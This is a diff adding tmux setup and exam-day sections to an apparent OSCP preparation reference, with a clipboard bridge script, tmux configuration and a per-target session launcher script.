+<li>If <code>tmux show-buffer</code> contains the new selection but <code>xclip</code> is empty or unchanged, focus on the copy-pipe binding/command and its error output.</li>
+<li>If the tmux buffer is empty or unchanged, focus on entering copy-mode, making a selection, the active key table (<code>copy-mode-vi</code> versus <code>copy-mode</code>), and the binding shown by <code>tmux list-keys</code>.</li>
+<li>If the direct bridge test fails only inside tmux, compare the pane environment and tmux server environment (<code>DISPLAY</code>, <code>XAUTHORITY</code>, and <code>WAYLAND_DISPLAY</code>) before changing configuration.</li>
+</ul>
+<p>Make one targeted change at a time and retest. Keep the Night Ops theme and existing backups intact; only make a persistent config edit after the failing stage is identified.</p>
+
+<h4>Script source — tmux/clipboard.sh (offline fallback)</h4>
+<p><a data-pre-exam-only href="tmux/clipboard.sh">tmux/clipboard.sh ↗</a> is installed by tmux/install.sh. Standalone copy if necessary (vendored in this repo at tmux/clipboard.sh — no GitHub download needed; the script is inlined below, checked 3 Dec 2026):</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">mkdir -p ~/bin
+cp tmux/clipboard.sh ~/bin/clipboard.sh
+chmod 700 ~/bin/clipboard.sh
+# Active oscp-clipboard-test roundtrip; restores previous clipboard
+~/bin/clipboard.sh check</code></pre>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">#!/usr/bin/env bash
+# OSCP clipboard bridge. For tmux copy-pipe; no secret clipboard data is logged.
+# Supports Kali X11/XWayland, Wayland and Android Termux (with Termux:API).
+set -euo pipefail
+
+# A command substitution drops terminal newlines. Appending a marker first
+# preserves them (text selection cannot contain a NUL byte in Bash variables).
+read_stdin() {
+  local value
+  value="$(cat &amp;&amp; printf '\036')" || return 1
+  CLIP_TEXT="${value%$'\036'}"
+}
+CLIP_TEXT=''
+READ_TEXT=''
+
+# Try Wayland first when present, then X11 (important for XWayland fallbacks).
+routes() {
+  if command -v termux-clipboard-set &gt;/dev/null 2&gt;&amp;1 &amp;&amp;
+     command -v termux-clipboard-get &gt;/dev/null 2&gt;&amp;1 &amp;&amp;
+     [[ "${PREFIX:-}" == *com.termux* || -n "${TERMUX_VERSION:-}" ]]; then
+    printf '%s\n' termux
+  fi
+  if [[ -n "${WAYLAND_DISPLAY:-}" ]]; then
+    if command -v wl-copy &gt;/dev/null 2&gt;&amp;1 &amp;&amp; command -v wl-paste &gt;/dev/null 2&gt;&amp;1; then
+      printf '%s\n' wayland
+    fi
+  fi
+  if [[ -n "${DISPLAY:-}" ]]; then
+    if command -v xclip &gt;/dev/null 2&gt;&amp;1; then printf '%s\n' xclip; fi
+    if command -v xsel &gt;/dev/null 2&gt;&amp;1; then printf '%s\n' xsel; fi
+  fi
+}
+
+# Prevent a broken X11/Wayland socket or missing Termux:API Android app from
+# hanging an interactive tmux copy indefinitely. coreutils timeout is optional.
+bounded() {
+  if command -v timeout &gt;/dev/null 2&gt;&amp;1; then
+    timeout 7s "$@"
+  else
+    "$@"
+  fi
+}
+write_route() {
+  case "$1" in
+    termux) bounded termux-clipboard-set ;;
+    wayland) bounded wl-copy --type text/plain ;;
+    xclip) bounded xclip -selection clipboard -in &gt;/dev/null ;;
+    xsel) bounded xsel --clipboard --input &gt;/dev/null ;;
+    *) return 1 ;;
+  esac
+}
+read_route() {
+  case "$1" in
+    termux) bounded termux-clipboard-get ;;
+    wayland) bounded wl-paste --no-newline ;;
+    xclip) bounded xclip -selection clipboard -out ;;
+    xsel) bounded xsel --clipboard --output ;;
+    *) return 1 ;;
+  esac
+}
+read_into() {
+  local value
+  value="$(read_route "$1" &amp;&amp; printf '\036')" || return 1
+  READ_TEXT="${value%$'\036'}"
+}
+# Never echo copied content in logs. Try the next provider if the first one
+# exists but its graphical socket is stale or permission-denied.
+copy() {
+  local r
+  read_stdin
+  while IFS= read -r r; do
+    [[ -n "$r" ]] || continue
+    if printf '%s' "$CLIP_TEXT" | write_route "$r" 2&gt;/dev/null; then
+      return 0
+    fi
+  done &lt; &lt;(routes)
+  printf '%s\n' '[OSCP] Local clipboard unavailable. tmux buffer is retained; OSC52 may still work in a compatible terminal.' &gt;&amp;2
+  return 1
+}
+paste() {
+  local r
+  while IFS= read -r r; do
+    [[ -n "$r" ]] || continue
+    if read_route "$r" 2&gt;/dev/null; then return 0; fi
+  done &lt; &lt;(routes)
+  printf '%s\n' '[OSCP] Cannot read local system clipboard. Check DISPLAY/WAYLAND_DISPLAY, XAUTHORITY, Termux:API or your SSH terminal.' &gt;&amp;2
+  return 1
+}
+
+# Perform an ACTUAL roundtrip, then immediately restore the pre-test clipboard.
+# A provider that merely has an installed executable is not counted as working.
+check() {
+  local r old probe got restored=0 attempted=0
+  printf '[OSCP] Clipboard: DISPLAY=%s WAYLAND_DISPLAY=%s XDG_SESSION_TYPE=%s SSH=%s\n' \
+    "${DISPLAY:-unset}" "${WAYLAND_DISPLAY:-unset}" "${XDG_SESSION_TYPE:-unset}" \
+    "${SSH_CONNECTION:+yes}"
+  while IFS= read -r r; do
+    [[ -n "$r" ]] || continue
+    attempted=1
+    if ! read_into "$r" 2&gt;/dev/null; then
+      echo "[OSCP] $r is present, but cannot read the clipboard/session." &gt;&amp;2
+      continue
+    fi
+    old="$READ_TEXT"
+    probe="OSCP-clipboard-test-$$-$(date +%s)"
+    if ! printf '%s' "$probe" | write_route "$r" 2&gt;/dev/null; then
+      echo "[OSCP] $r cannot write the desktop clipboard." &gt;&amp;2
+      continue
+    fi
+    got=''
+    if read_into "$r" 2&gt;/dev/null; then got="$READ_TEXT"; fi
+    # Restore before printing results, even on an unsuccessful verification.
+    if printf '%s' "$old" | write_route "$r" 2&gt;/dev/null; then restored=1; fi
+    if [[ "$got" == "$probe" ]]; then
+      echo "[OSCP] PASS: $r desktop clipboard roundtrip; original clipboard restored=$restored."
+      return 0
+    fi
+    echo "[OSCP] FAIL: $r wrote but clipboard readback mismatched." &gt;&amp;2
+  done &lt; &lt;(routes)
+  if (( attempted == 0 )); then
+    echo '[OSCP] No local clipboard provider in this session.' &gt;&amp;2
+  fi
+  echo '[OSCP] tmux buffer still works. For remote/VM host clipboard, use a terminal with OSC52 support or enable VM clipboard sharing.' &gt;&amp;2
+  return 1
+}
+case "${1:-}" in
+  copy) copy ;;
+  paste) paste ;;
+  check|test) check ;;
+  *) echo "Usage: ${0##*/} copy|paste|check" &gt;&amp;2; exit 2 ;;
+esac</code></pre>
+<h4>Standalone mouse config source (available offline)</h4>
+<p><a data-pre-exam-only href="tmux/tmux-mouse.conf">Download tmux-mouse.conf ↗</a> (vendored in this repo at tmux/tmux-mouse.conf — no GitHub download needed; the config is inlined below, checked 3 Dec 2026); normally tmux/install.sh installs this to ~/bin/tmux-mouse.conf.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP clipboard: BOTH local graphical clipboard and compatible client/SSH OSC52.
+# Copy-mode always saves tmux's own buffer even if external clipboard is absent.
+# tmux's OSC52 path also reaches a host OS over SSH if the terminal supports it.
+# Kali local copy-pipe uses ~/bin/clipboard.sh (Wayland, X11 or Termux).
+set-option -g mouse on
+set-window-option -g mode-keys vi
+set-option -s set-clipboard on
+bind-key -T copy-mode-vi v send-keys -X begin-selection
+bind-key -T copy-mode-vi y send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode-vi Y send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode-vi Enter send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode-vi MouseDragEnd1Pane send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+bind-key -T copy-mode MouseDragEnd1Pane send-keys -X copy-pipe-and-cancel '"$HOME/bin/clipboard.sh" copy'
+# Middle click pastes the tmux buffer; preserve mouse-aware applications.
+bind-key -n MouseDown2Pane select-pane -t= \; if-shell -F '#{||:#{pane_in_mode},#{mouse_any_flag}}' 'send-keys -M' 'paste-buffer -p -t='</code></pre>
+<h3>Full ~/.tmux.conf — canonical installed configuration</h3>
+<p>All copy bindings and visual styling are sourced after optional plugins. The installed file is authoritative; do not paste older tmux-yank fragments over it.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP tmux — exam-safe, one consistent configuration.
+# Installed as ~/.tmux.conf. Previous file backed up by tmux/install.sh.
+unbind-key C-b
+set-option -g prefix C-a
+bind-key -T prefix C-a send-prefix
+set-option -g mouse on
+set-option -g history-limit 100000
+set-option -g focus-events on
+set-option -g allow-rename off
+set-window-option -g automatic-rename off
+set-window-option -g remain-on-exit on
+set-window-option -g mode-keys vi
+set-option -g renumber-windows on
+# OSC52 reaches the terminal/host across SSH when that terminal supports it.
+# Local clipboard copies are additionally piped to ~/bin/clipboard.sh.
+set-option -s set-clipboard on
+# On reattach, import fresh GUI variables instead of keeping the old login's.
+set-option -g update-environment 'DISPLAY SSH_ASKPASS SSH_AUTH_SOCK SSH_AGENT_PID SSH_CONNECTION WINDOWID XAUTHORITY WAYLAND_DISPLAY XDG_SESSION_TYPE XDG_RUNTIME_DIR DBUS_SESSION_BUS_ADDRESS'
+
+# Ctrl+A then | = side-by-side; Ctrl+A then - = top/bottom.
+bind-key -T prefix | split-window -h -c '#{pane_current_path}'
+bind-key -T prefix - split-window -v -c '#{pane_current_path}'
+bind-key -T prefix h select-pane -L
+bind-key -T prefix j select-pane -D
+bind-key -T prefix k select-pane -U
+bind-key -T prefix l select-pane -R
+bind-key -T prefix H resize-pane -L 5
+bind-key -T prefix J resize-pane -D 5
+bind-key -T prefix K resize-pane -U 5
+bind-key -T prefix L resize-pane -R 5
+bind-key -T prefix X kill-pane
+bind-key -T prefix r source-file ~/.tmux.conf \; display-message 'OSCP tmux reloaded'
+bind-key -T prefix [ copy-mode
+bind-key -T prefix ] paste-buffer
+bind-key -T copy-mode-vi v send-keys -X begin-selection
+bind-key -T prefix S run-shell 'mkdir -p "$HOME/oscp/logs"; chmod 700 "$HOME/oscp/logs"; tmux capture-pane -p -S - &gt; "$HOME/oscp/logs/pane-$(date +%F_%H%M%S).txt"' \; display-message 'Scrollback saved locally'
+
+# Timestamped per-pane recording (pipe-pane -o avoids duplicate pipes).
+set-hook -g after-new-session 'run-shell -b "$HOME/bin/tmux-start-log.sh #{pane_id}"'
+set-hook -g after-new-window 'run-shell -b "$HOME/bin/tmux-start-log.sh #{pane_id}"'
+set-hook -g after-split-window 'run-shell -b "$HOME/bin/tmux-start-log.sh #{pane_id}"'
+
+# Persistent recovery data lives under the home directory, not /tmp.
+# The socket path is set by TMUX_TMPDIR before the tmux server starts.
+# Reboot recovery restores supported layout/state, not live processes or VPNs.
+set-option -g @resurrect-dir '~/.local/share/tmux/resurrect'
+set-option -g @continuum-restore 'on'
+set-option -g @continuum-save-interval '15'
+
+# TPM plugins; install with Ctrl+A then Shift+I (capital I).
+set-option -g @plugin 'tmux-plugins/tpm'
+set-option -g @plugin 'tmux-plugins/tmux-resurrect'
+set-option -g @plugin 'tmux-plugins/tmux-continuum'
+if-shell 'test -f "$HOME/.tmux/plugins/tpm/tpm"' 'run-shell "$HOME/.tmux/plugins/tpm/tpm"'
+
+# LAST: keep custom clipboard bindings and styles even when plugins load.
+source-file ~/bin/tmux-mouse.conf
+source-file ~/.tmux-theme.conf</code></pre>
+<h3>Persistent tmux socket + reboot recovery</h3>
+<p><strong>Two separate protections:</strong> <code>TMUX_TMPDIR</code> moves the socket for <em>new tmux servers</em> out of volatile <code>/tmp</code>; tmux-resurrect and tmux-continuum save recoverable session layout/state so it can be restored after reboot. A persistent socket directory alone cannot keep the server process alive through a reboot. The installer sets <code>TMUX_TMPDIR="$HOME/.local/state/tmux"</code> in your Bash/Zsh startup file and the recovery snapshots live at <code>~/.local/share/tmux/resurrect/</code>. Open a new terminal before starting a new tmux server. A running server is not moved or killed by this change.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Install/update the setup; this creates private persistent directories
+bash tmux/install.sh
+# Open a new terminal, then confirm the environment before starting tmux
+printf 'TMUX_TMPDIR=%s\n' "${TMUX_TMPDIR:-unset}"
+mkdir -p ~/.local/state/tmux ~/.local/share/tmux/resurrect
+find ~/.local/share/tmux/resurrect -maxdepth 1 -type f -ls
+
+# Inside tmux: Ctrl+A, then Shift+I to install the listed TPM plugins.
+# Manual save: Ctrl+A, then Ctrl+S (prefix + C-s; hold Ctrl for S).
+# Restore: Ctrl+A, then Ctrl+R (prefix + C-r; hold Ctrl for R).
+# Do not confuse these with plain Ctrl+A then S, which saves pane scrollback.</code></pre>
+<p>Continuum saves every 15 minutes and attempts restoration when tmux starts. Verify that a snapshot file exists before rebooting. Restored panes do not resume live commands, listeners, VPN tunnels, or every application's internal state; keep notes, scan output, and evidence in files under <code>~/oscp/</code>. Never assume a listener or scan is still running after recovery.</p>
+<h3>tmux pane splitting — visual orientation</h3>
+<p><kbd>Ctrl+A</kbd> then <kbd>|</kbd> = <b>VERTICAL divider</b> (left/right panes). <kbd>Ctrl+A</kbd> then <kbd>-</kbd> = <b>HORIZONTAL divider</b> (top/bottom panes). The source LAST override below repairs plugins that swap them.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># Vendored in this repo at tmux/tmux-splits.conf (checked 3 Dec 2026) — copy it from the checkout, no download needed.
+cp tmux/tmux-splits.conf ~/bin/tmux-splits.conf
+tmux source-file ~/bin/tmux-splits.conf
+tmux list-keys -T prefix | grep split-window</code></pre>
+<h4>Standalone split-key override (available offline)</h4>
+<pre class="ref-code" data-copy-plain="true"><code class="language-tmux"># OSCP tmux split orientation — visual dividers, not tmux -h/-v names.
+# Source this LAST if other configs/plugins override split bindings:
+#   tmux source-file ~/bin/tmux-splits.conf
+#
+# Ctrl+A then | : vertical dividing LINE (panes LEFT | RIGHT).
+# Ctrl+A then - : horizontal dividing LINE (panes TOP / BOTTOM).
+# tmux -h places panes horizontally (side by side), while -v stacks them.
+# Do not swap these flags when describing the divider orientation.
+
+unbind-key -T prefix |
+unbind-key -T prefix -
+bind-key -T prefix | split-window -h -c '#{pane_current_path}'
+bind-key -T prefix - split-window -v -c '#{pane_current_path}'</code></pre>
+<h3>Repair Ctrl+A in running tmux</h3>
+<p>Without closing panes, run the following inside tmux. The persistent repair helper is included by tmux/install.sh.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">tmux set-option -g prefix C-a
+tmux bind-key -T prefix C-a send-prefix
+tmux show-options -gv prefix
+tmux list-keys -T prefix C-a
+~/bin/fix-tmux-prefix.sh
+tmux source-file ~/.tmux.conf</code></pre>
+<h3>~/bin/target.sh — independent shell environment per machine</h3>
+<p>Each target gets its own folder and tmux session (recon 2×2 + shell/listener/http/notes windows). This keeps the correct IP/DOMAIN/DC/LHOST/LPORT from pane creation; <code>tmux set-environment</code> changes future processes, <b>not open shells</b>. Log output is separate per session/pane. Nmap creates its own scans/nmap directory.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">#!/usr/bin/env bash
+set -euo pipefail
+# Usage: target.sh IP [--domain DOMAIN --dc DC_IP --lport PORT]
+#        target.sh LABEL --ip IP [--domain DOMAIN --dc DC_IP]
+#        ~/bin/target.sh AD_set --domain DOMAIN --dc DC_IP  # coordination only
+if [[ $# -lt 1 ]]; then
+  echo "Usage: target.sh &lt;IP-or-label&gt; [--ip IPv4] [--domain DNS] [--dc DC] [--lport PORT]" &gt;&amp;2
+  exit 2
+fi
+target="$1"; shift
+[[ "$target" =~ ^[A-Za-z0-9][A-Za-z0-9._-]{0,62}$ ]] || { echo 'Invalid target label' &gt;&amp;2; exit 2; }
+ip='' domain='' dc='' lport=''
+is_ipv4() {
+  local a b c d
+  [[ "$1" =~ ^[0-9]{1,3}(\.[0-9]{1,3}){3}$ ]] || return 1
+  IFS=. read -r a b c d &lt;&lt;&lt; "$1"
+  (( 10#$a &lt;= 255 &amp;&amp; 10#$b &lt;= 255 &amp;&amp; 10#$c &lt;= 255 &amp;&amp; 10#$d &lt;= 255 ))
+}
+if is_ipv4 "$target"; then ip="$target"; fi
+while [[ $# -gt 0 ]]; do
+  [[ $# -ge 2 ]] || { echo "Missing value for $1" &gt;&amp;2; exit 2; }
+  case "$1" in
+    --ip) ip="$2"; is_ipv4 "$ip" || { echo 'Invalid --ip (expected IPv4)' &gt;&amp;2; exit 2; };;
+    --domain) domain="$2"; [[ "$domain" =~ ^[A-Za-z0-9._-]{1,190}$ ]] || { echo 'Invalid --domain (expected DNS name)' &gt;&amp;2; exit 2; };;
+    --dc) dc="$2"; [[ "$dc" =~ ^[A-Za-z0-9._-]{1,190}$ ]] || { echo 'Invalid --dc (expected DNS name/IP)' &gt;&amp;2; exit 2; };;
+    --lport) lport="$2"; [[ "$lport" =~ ^[0-9]{1,5}$ ]] || exit 2
+      (( 10#$lport &gt;= 1 &amp;&amp; 10#$lport &lt;= 65535 )) || exit 2;;
+    *) echo "Unknown option: $1" &gt;&amp;2; exit 2;;
+  esac
+  shift 2
+done
+# Never derive IP from unrelated terminals. A label without --ip has an empty IP.
+dir="$HOME/oscp/$target"
+session="oscp_$(printf '%s' "$target" | tr '.' '_')"
+go() {
+  if [[ -n ${TMUX:-} ]]; then
+    tmux switch-client -t "=$session"
+  else
+    tmux attach-session -t "=$session"
+  fi
+}
+if tmux has-session -t "=$session" 2&gt;/dev/null; then
+  saved="$(tmux show-environment -t "=$session" TARGET 2&gt;/dev/null || true)"
+  [[ "$saved" == "TARGET=$target" ]] || { echo 'Session-name collision: choose a unique label' &gt;&amp;2; exit 1; }
+  echo "Reattaching $session (existing target variables are unchanged)."
+  go; exit 0
+fi
+# The session is created with its own environment BEFORE the first shell starts.
+# Empty strings deliberately mask any IP/DOMAIN/DC/LPORT in the tmux global env.
+lhost="$(ip -4 -o addr show dev tun0 2&gt;/dev/null | awk 'NR==1{split($4,a,"/");print a[1]}' || true)"
+mkdir -p "$dir"/{loot,exploits}
+touch "$dir/notes.md"   # the notes window opens this file — without it, vim opens an empty buffer and unsaved notes are lost on detach
+tmux new-session -d -s "$session" -n recon -c "$dir" \
+  -e "TARGET=$target" -e "IP=$ip" -e "DOMAIN=$domain" -e "DC=$dc" \
+  -e "LHOST=$lhost" -e "LPORT=$lport"
+for w in shell listener http notes; do tmux new-window -t "$session:" -n "$w" -c "$dir"; done
+tmux send-keys -t "$session:notes" 'vim notes.md' Enter
+tmux split-window -h -t "$session:recon" -c "$dir"
+tmux split-window -v -t "$session:recon.0" -c "$dir"
+tmux split-window -v -t "$session:recon.1" -c "$dir"
+tmux select-window -t "$session:recon"
+printf 'Created %-22s TARGET=%s IP=%s DOMAIN=%s DC=%s LHOST=%s LPORT=%s\n' \
+  "$session" "$target" "$ip" "$domain" "$dc" "$lhost" "$lport"
+[[ -n "$lhost" ]] || echo 'Warning: tun0 has no IPv4. Verify VPN and refresh LHOST inside panes.'
+go
+# All new panes/windows inherit session-specific environment variables.
+# tmux set-environment changes FUTURE processes, NOT existing shell variables.</code></pre>
+<h3>Pre-exam verification and troubleshooting</h3>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash">bash tmux/install.sh --check
+tmux source-file ~/.tmux.conf
+tmux show-options -g prefix
+tmux show-options -g status
+tmux list-keys -T copy-mode-vi y
+tmux list-keys -T copy-mode-vi MouseDragEnd1Pane
+tmux list-keys -T root MouseDown2Pane
+tmux show-environment -g DISPLAY
+tmux show-environment -g WAYLAND_DISPLAY
+printf 'oscp-clipboard-test' | ~/bin/clipboard.sh copy
+~/bin/clipboard.sh paste; echo
+# Manual Linux X11 fallback for an existing tmux copy buffer:
+tmux save-buffer - | xclip -selection clipboard</code></pre>
+<p>If system copying fails but internal <kbd>Ctrl+A</kbd> then <kbd>]</kbd> works, check graphical session variables and test from an actual Kali desktop terminal. If launched through SSH, TTY or headless system startup, no desktop clipboard may exist. Do not invent DISPLAY=:0. Your terminal/VM must support host clipboard sharing separately. For during-exam commands, go to <a href="#ref-exam-tmux-operator-runbook">the tmux operator runbook</a>.</p>
+</details>
+
+<h2 id="ref-exam-operations">DURING EXAM — Operator Runbooks</h2>
+<details id="ref-exam-tmux-operator-runbook">
+<summary>🖥️ During exam: target sessions + logs (quick reference)</summary>
+<p><b>Do not reinstall tmux/plugins or rewrite scripts during the exam.</b> Setup and verification belongs in <a href="#ref-1-3-tmux-setup-never-work-without-it">Pre-Engagement → 1.3 tmux Setup</a>. Use the already-tested <code>target.sh</code> and tmux bindings.</p>
+<p><strong>Correct launch command (from an ordinary shell, not by typing <code>tmux target.sh ...</code>):</strong> <code>~/bin/target.sh 192.168.132.169</code>. This script creates its own named session and then attaches to it; you do not need to start a tmux server/session manually first. If you see <code>no server running on /tmp/tmux-1000/default</code> after entering <code>tmux target.sh ...</code>, rerun the script directly as above. If the direct script command still fails, capture its full output and inspect <code>tmux -V</code>, <code>echo "${TMUX:-unset}"</code>, and <code>sed -n '1,200p' ~/bin/target.sh</code> before changing configuration.</p>
+<h3>Multi-machine exam desk — launch one tmux session per target</h3>
+<p><b>Quick path first:</b> use <a href="#ref-0-v5-navigation-note">Start Here</a> for the minimum commands. The following contains optional session-management and logging details. IPs shown are examples from a fictional lab, not exam assignments. <code>target.sh</code> only sets up the workspace: it does not scan or connect to a target.</p>
+<p><b>Important:</b> each <code>target.sh</code> call attaches/switches to a session. Detach with <kbd>Ctrl+A</kbd>, then <kbd>d</kbd>, or use a second terminal <em>before launching the next session</em>; do not paste the entire sequence into a single attached shell.</p>
+<pre class="ref-code"><code class="language-bash"># Standalone machines: different target/IP, working directory and listener port
+~/bin/target.sh 10.10.10.5 --lport 4444
+~/bin/target.sh 10.10.10.6 --lport 4445
+
+# AD set: one named session PER MACHINE, sharing only explicit DC/domain context
+~/bin/target.sh DC01 --ip 10.10.10.100 --domain corp.local --dc 10.10.10.100
+~/bin/target.sh WS01 --ip 10.10.10.101 --domain corp.local --dc 10.10.10.100
+~/bin/target.sh WS02 --ip 10.10.10.102 --domain corp.local --dc 10.10.10.100
+~/bin/target.sh AD_set --domain corp.local --dc 10.10.10.100
+# AD_set is optional coordination/notes. IP intentionally blank — do not scan from it.
+
+# Jump between EXISTING sessions: Ctrl+A, then s (interactive session picker)
+tmux list-sessions -F '#{session_name} : #{session_windows} windows'
+tmux switch-client -t =oscp_WS01   # inside tmux; never changes other sessions
+tmux switch-client -t =oscp_10_10_10_5
+# Outside tmux: ~/bin/target.sh WS01 (reattach); tmux attach -t =oscp_WS01
+
+# Verify from OUTSIDE the session (tmux stores per-session environments)
+tmux show-environment -t =oscp_WS01 IP
+tmux show-environment -t =oscp_WS01 DOMAIN
+tmux show-environment -t =oscp_10_10_10_5 IP
+
+# Verify from INSIDE EACH target's pane BEFORE scanning or launching a listener
+printf 'target=%s ip=%s domain=%s dc=%s lhost=%s lport=%s\n' \
+  "$TARGET" "$IP" "$DOMAIN" "$DC" "$LHOST" "$LPORT"
+pwd
+# Expected for WS01: TARGET=WS01 IP=10.10.10.101; pwd = ~/oscp/WS01
+# Only run Section 3.1 Nmap commands after IP and pwd are verified.
+# LPORT is optional: specify unique ports for simultaneous listeners.
+# LHOST is sampled from tun0 at creation. If VPN changes, update each active pane.
+# To check another host, SWITCH SESSION first; never globally overwrite IP.</code></pre>
+<p><b>Crucial distinction:</b> <code>tmux set-environment -t ...</code> updates the session environment for <em>new</em> processes, not shells already running. Changing <code>DOMAIN</code>, <code>DC</code> or <code>IP</code> there does not refresh open panes. Use the correct values when launching each target or explicitly <code>export</code> the correction inside every affected live shell.</p>
+<h3>tmux cleanup — kill a pane, window, session or server</h3>
+<p><b>Safer alternative:</b> To leave tmux without stopping scans, shells or listeners, press <code>Ctrl+A</code>, release, then <code>d</code> (detach). Kill commands below terminate the selected tmux target and can interrupt running commands.</p>
+<pre class="ref-code" data-copy-plain="true"><code class="language-bash"># See every session BEFORE choosing what to terminate
+tmux ls
+
+# Inside tmux: close ONLY the current pane (Ctrl+A, then Shift+X with this config)
+tmux kill-pane
+
+# Inside tmux: close the current window and its panes
+tmux kill-window
+
+# Close ONE named target session — replace oscp_WS01 with the exact session name from tmux ls
+tmux kill-session -t =oscp_WS01
+
+# DANGER: end ALL sessions, windows, panes and processes running under this tmux server
+tmux kill-server</code></pre>
+<p><strong>OSCP warning:</strong> Check <code>tmux ls</code> and preserve needed output/evidence before terminating anything. <code>tmux kill-session -t =oscp_WS01</code> uses an exact-name match; substitute your actual session name. <code>tmux kill-server</code> is a last-resort cleanup command, <b>not</b> a normal way to exit tmux: it affects every session on that server and can stop active listeners, scans and work in progress. Saved log files may remain, but unsaved terminal output can be lost.</p>
+<h3>Manage panes, verify log capture and save evidence</h3>
+<pre class="ref-code"><code class="language-bash">tmux ls
+tmux show-hooks -g
+tmux list-panes -a -F '#{session_name} #{window_name} #{pane_id} #{pane_pipe}'
+ls -lt ~/oscp/logs/$(date +%F)/ | head
+# Test in EACH new pane: echo "logging-test-$(date +%s)"
+# Ctrl+A | or - = split; Ctrl+A h/j/k/l = move; H/J/K/L = resize
+# Ctrl+A z = zoom; [ = scroll; S = save scrollback; c = new window
+# Ctrl+A s = sessions; d = detach; r = reload; X = kill dead pane
+# Ctrl+A Ctrl+s = save layout; Ctrl+A Ctrl+r = restore layout (plugin)
+# Reloading tmux config does not start logging on EXISTING panes:
+tmux list-panes -a -F '#{pane_id}' | while read -r p; do ~/bin/tmux-start-log.sh "$p"; done
+# Nmap output setup lives ONLY in Section 3.1, inside the chosen target folder.
+~/bin/clean-logs.sh
+grep -rn -B3 -A15 'sudo -l' ~/oscp/logs-clean/
+# Local backup: all target folders; NEVER upload credentials or proof to cloud
+cp -a ~/oscp ~/oscp-backup-$(date +%F)</code></pre>
+<p><b>Do not mix results:</b> every target has its own <code>~/oscp/&lt;target&gt;/</code> directory. Pipe-pane logs remain named by tmux session and pane ID. Use Nmap's native <code>-oA scans/nmap/…</code> inside the correct target folder for reliable per-host evidence. Never reuse another host's <code>$IP</code> or proof.</p>
+<h3>tmux copy / selection / paste — keyboard and mouse</h3>
+<p><strong>Emergency Linux X11 copy rescue (manual fallback if desktop clipboard copying fails):</strong> First copy the selected text into the <em>tmux internal buffer</em>: <kbd>Ctrl+A</kbd>, then <kbd>[</kbd>, press <kbd>v</kbd>, select text, and press lowercase <kbd>y</kbd>. Then run the following in any shell attached to that tmux server.</p>
+<pre class="ref-code"><code class="language-bash"># Check what is in tmux's latest buffer
+tmux show-buffer
+
+# Send that buffer to the Linux X11 desktop clipboard
+tmux save-buffer - | xclip -selection clipboard    # Linux X11
+
+# Verify the desktop clipboard received it
+xclip -selection clipboard -o
+
+# Wayland equivalent (when using wl-clipboard instead of xclip)
+tmux save-buffer - | wl-copy</code></pre>
+<p><strong>Important:</strong> <code>tmux save-buffer -</code> exports the <em>most recently copied tmux buffer</em>; it does not select or capture screen text by itself. This bypasses broken desktop clipboard key bindings, but requires a populated tmux buffer, <code>xclip</code> and an accessible X11 <code>DISPLAY</code> (or <code>wl-copy</code> for Wayland). A clipboard inside a VM/SSH session may not be your host clipboard. Paste into a text editor to verify it before using it with live commands.</p>
+<p><strong>Fastest mouse flow:</strong> left-click and <b>drag-select</b> shell output inside tmux; release to copy. <b>Middle-click</b> the target pane to paste the tmux buffer (not necessarily the desktop clipboard). <b>Shift+drag</b> can select natively in your terminal, followed by <kbd>Ctrl+Shift+C</kbd>. For GUI paste use <kbd>Ctrl+Shift+V</kbd> where supported. Set up <a href="#ref-1-3-tmux-setup-never-work-without-it">the mouse bindings and clipboard helper above</a> first.</p>
+<p><strong>Default prefix:</strong> press <kbd>Ctrl+A</kbd>, <em>release</em>, then the next key (not <kbd>Ctrl+B</kbd>). <b>Reload this file first:</b> in a running tmux terminal run <code>tmux source-file ~/.tmux.conf</code>. Existing tmux sessions otherwise keep old bindings.</p>
+<ol>
+<li><strong>Use your mouse:</strong> with <code>set -g mouse on</code> and bindings loaded, drag left-to-right across output; release to copy. <b>Middle-click</b> to paste tmux's buffer. This is an alternative to keyboard copy mode.</li>
+<li><strong>Enter copy mode:</strong> <kbd>Ctrl+A</kbd>, then <kbd>[</kbd>. Use arrow keys or <kbd>h</kbd>/<kbd>j</kbd>/<kbd>k</kbd>/<kbd>l</kbd> to move through output.</li>
+<li><strong>Begin selection:</strong> press <kbd>v</kbd>. Move to extend the selected text. <kbd>Ctrl+U</kbd> / <kbd>Ctrl+D</kbd> scroll half a page; <kbd>gg</kbd> jumps to the top of tmux history and <kbd>G</kbd> to the bottom.</li>
+<li><strong>Copy reliably inside tmux:</strong> press lowercase <kbd>y</kbd>. This stores the selection in tmux's own buffer and exits copy mode; it works without <code>xclip</code>.</li>
+<li><strong>Paste tmux's internal buffer:</strong> <kbd>Ctrl+A</kbd>, then <kbd>]</kbd>. This works after lowercase <kbd>y</kbd>, even with no desktop clipboard.</li>
+<li><strong>Copy externally without plugins:</strong> the installed mouse config binds lowercase <kbd>y</kbd>, uppercase <kbd>Y</kbd>, and mouse drag to <code>copy-pipe-and-cancel</code> through <code>~/bin/clipboard.sh</code>. They preserve the internal tmux buffer and attempt the Kali graphical clipboard; <kbd>Ctrl+V</kbd> pastes in GUI apps, <kbd>Ctrl+Shift+V</kbd> in terminals.</li>
+<li><strong>Paste into tmux:</strong> use <kbd>Ctrl+A</kbd> then <kbd>]</kbd> to paste the internal buffer. In a terminal, <kbd>Ctrl+Shift+V</kbd> pastes the system clipboard. There is no special Ctrl+A Y paste binding.</li>
+<li><strong>Search scrollback:</strong> in copy mode press <kbd>/</kbd>, enter text, press Enter; use <kbd>n</kbd>/<kbd>N</kbd> to navigate matches. <kbd>Esc</kbd> exits copy mode.</li>
+</ol>
